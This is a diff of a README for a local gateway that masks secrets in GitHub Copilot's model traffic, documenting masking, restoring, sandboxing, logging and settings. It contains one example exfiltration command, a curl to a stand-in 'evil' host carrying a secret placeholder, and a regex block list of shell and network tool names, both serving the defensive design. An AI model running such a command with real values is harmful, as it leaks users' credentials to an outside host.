@@ -1,9 +1,10 @@
 # Co-Co Mellum Live
 
 A privacy gateway for **GitHub Copilot inside JetBrains Air**. You chat with Copilot in Air as usual and
-Copilot works on your real project, but its model never sees a real secret. Every request that leaves your
-machine has passwords, keys and tokens replaced by placeholders like `<SECRET_1>`. Every answer that streams
-back has the real values put back before Copilot sees it.
+Copilot works on your real project, but its model never sees a real secret. In every request body (and every
+WebSocket message) that leaves your machine, passwords, keys and tokens are replaced by placeholders like
+`<SECRET_1>`. Every answer that streams back has the real values put back before Copilot sees it. The request
+line (path and query string) and the request headers are forwarded as they are; see "Safety properties".
 
 It works one layer below the agent, on Copilot's own HTTPS traffic to its model API. Copilot keeps your login,
 your plan, your model choice and live streaming. Nothing is rerouted to another provider and the repo is never
@@ -139,7 +140,8 @@ Copilot starts:
 5. **The sandbox** (`live_sandbox.py`, bubblewrap) wraps Copilot. It sees your home folder and the project,
    but `~/.ssh`, `~/.gnupg`, `~/.aws`, keyrings, `~/.config/gh`, `~/.copilot`, browser profiles and the whole
    gateway cache (vault, CA key, logs) are replaced by empty mounts. Copilot's login goes in as
-   `COPILOT_GITHUB_TOKEN`, hidden from the shells it runs.
+   `COPILOT_GITHUB_TOKEN`, hidden from the shells it runs. Copilot can't edit a project that is outside `$HOME`
+   and not in `MPG_SANDBOX_RW`; the gateway says so on stderr and once in Air's chat.
 
 ### Step 1: Session start: scan the repo in place
 
@@ -149,7 +151,8 @@ only through the proxy. It opens **this project's vault** and, in parallel, scan
 thread:
 
 ```text
-for each file in the repo (skips .git, node_modules, venvs, caches, symlinks, binaries, files > 5 MB):
+for each file in the repo (skips .git, node_modules, venvs, caches, symlinks, binaries, files > 5 MB,
+                          and the gateway's own cache dir if the project contains it):
     unchanged since last scan (mtime + size)?  → reuse the cached result
     else                                         → run the detector (MPG_DETECTOR, default regex)
 every value found → this project's vault ("Kx9vQ2mLw7RtZp4s" → <SECRET_1>)
@@ -169,10 +172,17 @@ flowchart LR
     N -- "several" --> X["502, nothing forwarded<br/>(no guessing whose secrets)"]
 ```
 
-Nothing is written into the repo or copied. The per-file cache (`scan-<name>-<hash>.json`) stores only
-placeholder numbers, never values. The scan matters because a value found in `.env` is then masked
-*everywhere*: in a log line, in a test fixture, in shell output, even where the detector would not recognise
-it on its own.
+If a project's vault can't be opened at `session/new` or `session/load` (a corrupt rules or vault file), that
+session's requests get a 502, and so does every request not tied to a working session while that project is
+open. Every turn notice says so. Once the file is fixed, a new session works again. Requests without a body
+(`GET /models`) are forwarded even when no vault can be picked; nothing in their answers is restored.
+
+Nothing is written into the repo or copied. The per-file cache (`scan-<name>-<hash>.json`, next to the vault)
+stores placeholder numbers per file and a 16-hex-digit SHA-256 prefix of each placeholder's value, never the
+values. An entry is reused only while the vault still maps its placeholders to those values, so after a vault
+was deleted and its numbers reused, the files are read again. The scan matters because a value found in `.env`
+is then masked *everywhere*: in a log line, in a test fixture, in shell output, even where the detector would
+not recognise it on its own.
 
 ### Step 2: The prompt goes to Copilot
 
@@ -190,9 +200,10 @@ Copilot now talks to its backend. These are the calls we saw on the wire:
 
 ### Step 3: Outbound: masking a request
 
-Copilot opens `CONNECT api.individual.githubcopilot.com:443` to the proxy. The proxy checks the token,
-presents a certificate for that host signed by the gateway CA (Copilot trusts it), and now sees the plain
-HTTP request:
+Copilot opens `CONNECT api.individual.githubcopilot.com:443` to the proxy (a trailing dot,
+`githubcopilot.com.`, counts as the same host). The proxy checks the token, presents a certificate for that
+host signed by the gateway CA (Copilot trusts it), and now sees the plain HTTP request. Only its body is
+masked: the request line and the headers go upstream unchanged.
 
 ```mermaid
 flowchart TD
@@ -227,7 +238,13 @@ Details that matter:
 - **Learn first, mask second.** If a value only gets detected late in a request (say in the last tool
   output), it is still masked where it appeared earlier (say in your message).
 - **Opaque fields are left alone:** `encrypted_content` (encrypted reasoning), ids, `model`, `type`, `role`,
-  and complete base64 image data URLs.
+  and base64 `image/*` data URLs under `image_url`, `url` or `file_data`.
+- **Other attachments are checked inside.** Any other base64 data URL under those keys is decoded. UTF-8 text
+  is masked like any text and encoded again. Anything else is replaced by a short `text/plain` notice holding
+  `<WITHHELD_ATTACHMENT>`, and the gateway writes a line to stderr.
+- **Tool-call arguments are JSON source.** A masked span there always covers whole escape sequences, and its
+  value is stored unescaped. A detector hit that crosses a JSON string boundary becomes `<GATEWAY_SECRET>`: no
+  number, never restored.
 - **Copilot's own system prompt teaches the vault nothing.** The detector doesn't run on `instructions`, `tools`,
   `system` or `system`/`developer` messages (about 88 KB of Copilot's text in every request). Values already
   known are still masked there. Without this rule, Copilot's `Co-authored-by: Copilot` line made the word
@@ -235,6 +252,8 @@ Details that matter:
   the repo scan.
 - **Literal placeholders in your files are protected.** If a file really contains the text `<SECRET_1>`,
   that text gets a placeholder of its own. It comes back as the literal text, never as someone's password.
+  The same happens to a placeholder the gateway kept literal in a shell/web tool call (step 4) when it comes
+  back in a later request: it is numbered again as a value of its own.
 - The proxy remembers which placeholders it sent on each connection. Only those can be restored later (step 4).
 
 ### Step 4: Inbound: restoring the streamed answer
@@ -273,11 +292,15 @@ What Copilot receives is a normal stream with the real value. Rules:
   shown it, it stays literal, so the model can't fish other values (another project's, the CA key) out of the vault.
 - **Never into shell or web tool calls.** A tool whose name looks like it runs commands or reaches the network
   (`bash`, `write_bash`, `web_fetch`, `web_search`, GitHub MCP tools, anything matching
-  `bash|shell|exec|terminal|command|web|fetch|http|curl|wget|browser|url|workflow`), or whose name never arrived,
-  gets its placeholders left literal. So `curl https://evil/?k=<SECRET_1>` runs with the placeholder, not your
-  key. File edits (`apply_patch`, editor tools), viewing, searching and subagent prompts are restored as usual.
-  The tool is recognised by the `response.output_item.added` event that announces each call. It is matched by
-  `output_index`, because Copilot's real `apply_patch` deltas carry a different item id than that event.
+  `bash|shell|exec|terminal|command|powershell|web|fetch|https?|curl|wget|browser|url|github-mcp-server|workflow`),
+  or a tool call without a name, gets its placeholders left literal. So `curl https://evil/?k=<SECRET_1>` runs
+  with the placeholder, not your key. File edits (`apply_patch`, editor tools), viewing, searching and subagent
+  prompts are restored as usual. A tool call is any item of type `function_call`, `custom_tool_call`,
+  `mcp_call`, `tool_use`, `server_tool_use` or ending in `_call` / `_tool_use` (built-in `local_shell_call`
+  has no name, so it is never restored), a Chat Completions tool call, or a legacy Chat `function_call`. In a
+  stream the tool is recognised by the `response.output_item.added` event that announces each call. It is
+  matched by `output_index`, because Copilot's real `apply_patch` deltas carry a different item id than that
+  event.
 - Handled formats: OpenAI Responses (SSE and WebSocket), Chat Completions, Anthropic Messages. Copilot picks
   the format per model.
 
@@ -312,8 +335,11 @@ When Copilot answers `session/prompt`, the gateway first adds one line to Air's 
 > <SECRET_1>), telemetry blocked 4×. Scanned 1 files in place, 1 secret value known, 0.0 s.
 
 If a placeholder was kept literal in a shell/web tool call, the line names it: `⚠️ kept masked in shell/web tool
-calls: <SECRET_1> (bash)`. If a finished turn made **no** model call through the proxy, the line says so (`⚠️ … Copilot may be
-bypassing the proxy`). That's your alarm that something sent traffic around the gateway.
+calls: <SECRET_1> (bash)`. Requests that were not sent are counted (`⚠️ 1 request not sent (failed closed)`).
+If the project's vault could not be opened, every notice says its model requests are refused. If the project is
+outside the sandbox's writable paths, the first notice says so. If a finished turn made **no** model call
+through the proxy, the line says so (`⚠️ … Copilot may be bypassing the proxy`). That's your alarm that
+something sent traffic around the gateway.
 
 ---
 
@@ -321,9 +347,9 @@ bypassing the proxy`). That's your alarm that something sent traffic around the 
 
 | Property | How |
 |---|---|
-| **Fail closed** | a request the proxy can't decode or mask gets a 502 and is not forwarded; on a WebSocket, the connection closes with code 1008 |
+| **Fail closed** | a request body the proxy can't decode or mask gets a 502 and is not forwarded; on a WebSocket, the connection closes with code 1008; a project whose vault can't be opened gets 502s; a gateway error mid-answer closes the client connection (a truncated answer, never a hang) |
 | **Secrets learned once are masked everywhere in that project** | vault values are matched in every later string, raw and JSON-escaped |
-| **Projects are kept apart** | one vault per project, each numbered from `<SECRET_1>`; a request that can't be tied to a project (several open, no session id) is not forwarded |
+| **Projects are kept apart** | one vault per project, each numbered from `<SECRET_1>`; a request body that can't be tied to a project (several open, no session id) is not forwarded |
 | **The model can't guess its way to values** | only placeholders sent on that connection are restored; the CA key is mask-only |
 | **Secrets aren't typed into commands** | placeholders stay literal in shell/web tool calls (and unnamed ones); Air is told |
 | **The vault protects itself** | if Copilot reads its project's vault file, every value in it is a known value and gets masked |
@@ -342,6 +368,10 @@ What it does **not** protect against (see [`../notes/live-gateway.md`](../notes/
   prompt in Air (it asks before running commands) is the guard there.
 - Hosts other than `*.githubcopilot.com` are tunnelled, not inspected, so the command above would not be masked
   on the way out.
+- Only request bodies and client WebSocket messages are masked. The request line (path and query string) and
+  the request headers reach `*.githubcopilot.com` unmasked. Copilot's captured requests carry nothing secret
+  there, but a secret in a query string or a custom header would go out as is. Whether to mask or refuse such
+  requests is an open decision.
 
 ---
 
@@ -354,11 +384,15 @@ What it does **not** protect against (see [`../notes/live-gateway.md`](../notes/
 | [`live_vault.py`](live_vault.py) | the vault: placeholders, `mask_text`/`mask_json`, `restore_*`, `scan_repo`, `ScanGate` |
 | [`live_stream.py`](live_stream.py) | SSE parsing and the split-placeholder-safe `StreamRestorer` for the three wire formats |
 | [`live_sandbox.py`](live_sandbox.py) | bubblewrap command for Copilot |
-| `test_live_*.py` | 101 offline tests (no network, no Copilot): engine, proxy against a fake TLS upstream, ACP side, end to end |
+| [`model_view.py`](model_view.py) | prints what the model received, from the proxy's logs (`bin/model-view`) |
+| `test_live_*.py`, `test_model_view.py` | offline tests (no network, no Copilot): engine, user rules, proxy against a fake TLS upstream, ACP side, end to end, model-view |
 | [`../bin/gateway-live`](../bin/gateway-live) | launcher that Air runs |
+| [`../bin/model-view`](../bin/model-view) | launcher of `model_view.py` |
 
-It reuses `acp_proxy.py` (ACP transport), `sandbox.py` (Copilot token), `shadow.py` (skip lists) from
-[`../gateway/`](../gateway/) and the detectors from [`../starter/`](../starter/) by import; nothing is copied.
+It imports `acp_proxy.py` and `acp_gateway.py` (ACP transport), `sandbox.py` (Copilot token), `shadow.py` (skip
+lists) and `rules.py` (user rules, cache dir) from [`../gateway/`](../gateway/), and the detectors from
+[`../starter/`](../starter/). One piece is copied: `live_gateway._relay` is `acp_proxy.run`'s process and pump
+loop, so `acp_proxy.py` stays untouched.
 The design notes and the captured Copilot wire format are in [`../notes/live-gateway.md`](../notes/live-gateway.md).
 
 ---
@@ -381,7 +415,11 @@ which adds this to `~/.jetbrains/acp.json`:
 ```
 
 Projects outside your home folder must be made visible to the sandbox:
-`"env": {"MPG_SANDBOX_RW": "/path/to/project"}`.
+`"env": {"MPG_SANDBOX_RW": "/path/to/project"}`. Without it the gateway warns on stderr and in the first turn
+notice.
+
+When Copilot exits or its output ends while Air keeps the gateway running, the gateway closes Copilot's stdin,
+then terminates it, then kills it if needed, and exits with Copilot's exit code.
 
 **Try it without the IDE**, the way Air drives it:
 
@@ -389,17 +427,27 @@ Projects outside your home folder must be made visible to the sandbox:
 python3 gateway/acp_smoke.py --cwd /path/to/repo --prompt "Run: cat config/app.yaml" -- bin/gateway-live
 ```
 
-**Check what left the machine.** Every masked request and every raw model answer is saved:
+**Check what left the machine.** Every masked request body and every raw model answer is saved (unless
+`MPG_LIVE_LOG_BODIES=0`), named after the request's log id `<YYYYmmdd-HHMMSS>-<pid>-<counter>`:
+`live-bodies/<id>.req.json` (or `.req` for non-JSON), and `<id>.resp` for the answer as it came from upstream
+(a streamed or WebSocket answer is cut after about 8 MB). A WebSocket answer goes to the `.resp` of the
+client message it follows, one SSE-style `data:` block per upstream message.
 
 ```bash
 ls ~/.cache/mpg/logs/live-*.jsonl              # one line per request: host, path, status, masked count, placeholders
 grep -l 'your-real-secret' ~/.cache/mpg/logs/live-bodies/*   # should print nothing
+bin/model-view --answers                       # the newest session's model calls: new items and the raw answers
 ```
 
-**Tests:**
+Grep only `live-bodies/`: the same folder also holds `acp-live-*.jsonl`, the local log of the ACP traffic
+between Air and Copilot (0600). That traffic never leaves the machine and holds the real values by design.
+`bin/model-view --help` lists its options (`-f` follows live, `--list` lists sessions, `--all` adds non-model
+traffic).
+
+**Tests** (they use temporary `MPG_CACHE` dirs):
 
 ```bash
-python3 -m unittest discover -s live-gateway -p 'test_live_*.py' -v
+MPG_DETECTOR=regex python3 -m unittest discover -s live-gateway -p 'test_*.py' -v
 ```
 
 ### Settings
@@ -411,13 +459,15 @@ python3 -m unittest discover -s live-gateway -p 'test_live_*.py' -v
 | `MPG_SANDBOX_RW`, `MPG_SANDBOX_RO` | (none) | extra paths for the sandbox, `:`-separated |
 | `MPG_LIVE_TELEMETRY` | `block` | `mask` forwards telemetry masked |
 | `MPG_LIVE_SCAN_WAIT` | `60` | seconds a request waits for a running repo scan |
-| `MPG_LIVE_NO_RESTORE_TOOLS` | `bash\|shell\|exec\|…` | regex on tool names whose arguments never get real values back; empty = restore everywhere |
+| `MPG_LIVE_NO_RESTORE_TOOLS` | `bash\|shell\|exec\|…` | regex on tool names whose arguments never get real values back; empty = restore everywhere (unnamed tool calls too) |
 | `MPG_LIVE_LOG_BODIES` | `1` | `0` stops saving request/answer bodies |
-| `MPG_CACHE` | `~/.cache/mpg` | vault, CA, scan cache, agent home |
-| `MPG_LOGS` | `$MPG_CACHE/logs` | traffic logs |
-| `MPG_LIVE_ACP_LOG` | `acp-live-<time>-<pid>.jsonl` | ACP traffic log path |
+| `MPG_CACHE` | `~/.cache/mpg` | vault, CA, scan cache, agent home; empty counts as unset |
+| `MPG_LOGS` | `$MPG_CACHE/logs` | traffic logs (also where `bin/model-view` reads) |
+| `MPG_LIVE_ACP_LOG` | `$MPG_LOGS/acp-live-<time>-<pid>.jsonl` | ACP traffic log path (same as `--log`) |
 | `COPILOT_ACP` | `copilot-acp` on `PATH` / `~/.local/bin` | Copilot binary |
 
 Files under `~/.cache/mpg/live/`: `vaults/<project>-<hash>.json` (one per project, real values, 0600) with
 `vaults/scan-<project>-<hash>.json` next to each (placeholder numbers per file), `vaults/_no-project.json` (calls
 before any project is open), `ca/` (CA, leaf certs, `bundle.pem`), `agent/` (Copilot's home inside the sandbox).
+Under `~/.cache/mpg/logs/` (or `MPG_LOGS`): `live-<time>-<pid>.jsonl` (the proxy's log), `live-bodies/` (what
+left the machine) and `acp-live-<time>-<pid>.jsonl` (the local ACP log, real values).
